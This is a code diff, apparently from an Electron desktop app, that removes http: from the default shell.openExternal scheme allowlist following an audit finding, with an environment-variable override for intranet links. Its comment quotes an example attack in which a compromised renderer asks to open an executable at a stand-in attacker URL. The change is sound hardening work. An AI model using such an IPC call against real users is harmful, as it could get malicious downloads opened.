@@ -14,7 +14,23 @@ import {
 } from './auto-updater.js';
 
 // Allowlist for shell.openExternal — only safe URL schemes are permitted.
-const ALLOWED_EXTERNAL_SCHEMES = new Set(['https:', 'http:', 'mailto:']);
+//
+// SEC-H5 (audit v0.4.2): `http:` was previously allowed without further
+// scrutiny. Removed by default: a compromised renderer that calls
+// `ipcRenderer.invoke('shell:openExternal', 'http://attacker/x.exe')`
+// could ask the default browser to open arbitrary content. The renderer
+// fetches its own API over `http://localhost:7432` but that never goes
+// through this IPC channel (it uses plain `fetch`). Real-world outbound
+// links from the UI are https (GitHub docs, update server, ollama.com,
+// etc.) + mailto — those stay.
+//
+// Callers that legitimately need http (e.g. plain-HTTP corporate intranet
+// link) can still set `SYNCVAULT_ALLOW_HTTP_OPEN=1`. Default is off.
+const ALLOWED_EXTERNAL_SCHEMES = new Set(
+  process.env['SYNCVAULT_ALLOW_HTTP_OPEN'] === '1'
+    ? ['https:', 'http:', 'mailto:']
+    : ['https:', 'mailto:'],
+);
 
 // Idempotent re-registration — safe to call multiple times.
 const CHANNELS = [
